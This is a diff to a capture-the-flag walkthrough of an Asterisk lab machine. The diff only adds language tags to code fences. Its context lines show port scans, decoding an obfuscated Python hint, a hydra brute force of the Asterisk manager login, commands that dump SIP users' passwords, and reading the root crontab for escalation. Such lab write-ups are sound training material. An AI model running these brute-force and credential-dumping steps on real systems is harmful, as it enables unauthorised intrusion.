@@ -69,7 +69,7 @@ nmap -sVC -p22,80,1720,2000,5038 -oN service $TARGET
 ```
 
 **Output**
-```
+```text
 22/tcp   open  ssh
 80/tcp   open  http
 1720/tcp open  h323q931
@@ -103,7 +103,7 @@ https://github.com/zrax/pycdc
 ```
 
 **Output**
-```
+```python
 import pyfiglet
 o0OO00 = pyfiglet.figlet_format('Hello!!')
 oO00oOo = '476f6f64206a6f622c2075736572202261646d696e2220746865206f70656e20736f75726365206672616d65776f726b20666f72206275696c64696e6720636f6d6d756e69636174696f6e732c20696e7374616c6c656420696e20746865207365727665722e'
@@ -126,7 +126,7 @@ python2 output.py
 ```
 
 **Output**
-```
+```text
 Good job, user "admin" the open source framework for building communications, installed in the server.
 Good job reverser, python is very cool!Good job reverser, python is very cool!Good job reverser, python is very cool!
 ```
@@ -138,7 +138,7 @@ Good job reverser, python is very cool!Good job reverser, python is very cool!Go
 nmap -sU --top-ports 2000 -n -Pn --min-rate 2000 $TARGET --open -oN udp-top-2000
 ```
 **Output**
-```
+```text
 PORT     STATE SERVICE
 5060/udp open  sip
 ```
@@ -149,7 +149,7 @@ hydra -l admin -P /usr/share/wordlists/rockyou.txt $TARGET -s 5038 asterisk
 ```
 
 **Output**
-```
+```text
 [DATA] attacking asterisk://10.130.142.39:5038/
 [5038][asterisk] host: 10.130.142.39   login: admin   password: abc123
 1 of 1 target successfully completed, 1 valid password found
@@ -180,7 +180,7 @@ COMMAND: sip show history
 ```
 
 **Output**
-```
+```text
 !   -- Execute a shell command
 ```
 ### Version 
@@ -190,7 +190,7 @@ COMMAND: core show version
 ```
 
 **Output**
-```
+```text
 Output: Asterisk 16.12.0 built by root @ ubuntu on a x86_64 running Linux on 2020-08-10 21:32:11 UTC
 ```
 
@@ -200,7 +200,7 @@ action: command
 command: sip show users  
 ```
 **Output**
-```
+```text
 Output: harry                      p4ss#w0rd!#                       test             No   No        
 ```
 ## Test SSH connection 
@@ -224,7 +224,7 @@ cat /etc/crontab
 ```
 
 **Output**
-```
+```text
 *  *    * * *   root    cd /root/java/ && bash run.sh
 ```
 
